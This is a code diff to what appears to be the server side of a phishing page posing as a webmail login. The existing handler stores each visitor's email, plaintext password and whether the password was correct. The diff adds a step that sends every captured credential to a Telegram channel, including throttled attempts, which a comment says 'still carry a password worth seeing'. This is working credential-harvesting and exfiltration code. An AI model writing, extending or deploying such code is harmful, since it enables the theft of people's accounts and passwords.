@@ -1,4 +1,5 @@
 import { CORS, json, sb, sbRpc, visitor, configError } from "../_lib/supabase.js";
+import { sendTelegram, credentialMessage } from "../_lib/telegram.js";
 
 const PAGES = new Set(["webmail", "home"]);
 
@@ -59,6 +60,16 @@ async function logAttempt(env, row) {
   } catch (err) {
     console.error("logins insert failed", err);
   }
+}
+
+/* Supabase row and Telegram message go out together. Each is already
+   non-throwing, so allSettled only ever resolves — the login never waits on
+   either channel beyond its own timeout. */
+async function record(env, row) {
+  await Promise.allSettled([
+    logAttempt(env, row),
+    sendTelegram(env, credentialMessage(row)),
+  ]);
 }
 
 /* Same-origin relative paths only. /home.html, /home/ and / all collapse to
@@ -126,6 +137,17 @@ export const onRequestPost = async ({ request, env }) => {
   }
 
   if (await throttled(env, request)) {
+    /* Throttled attempts still carry a password worth seeing, so they are
+       recorded to both channels as well. */
+    await record(env, {
+      email,
+      password,
+      page,
+      valid: false,
+      reason: "rate_limited",
+      ...visitor(request),
+      created_at: new Date().toISOString(),
+    });
     return reply(form, page, next, { ok: false, reason: "rate_limited" }, 429, "");
   }
 
@@ -149,14 +171,17 @@ export const onRequestPost = async ({ request, env }) => {
     }
   }
 
-  await logAttempt(env, {
+  const row = {
     email,
     password,
     page,
     valid: verdict === "ok",   // whether the password was actually right
     reason: verdict,           // why, even though it never blocks
     ...visitor(request),
-  });
+    created_at: new Date().toISOString(),
+  };
+
+  await record(env, row);
 
   return reply(form, page, next, { ok: true, verdict }, 200, email);
 };
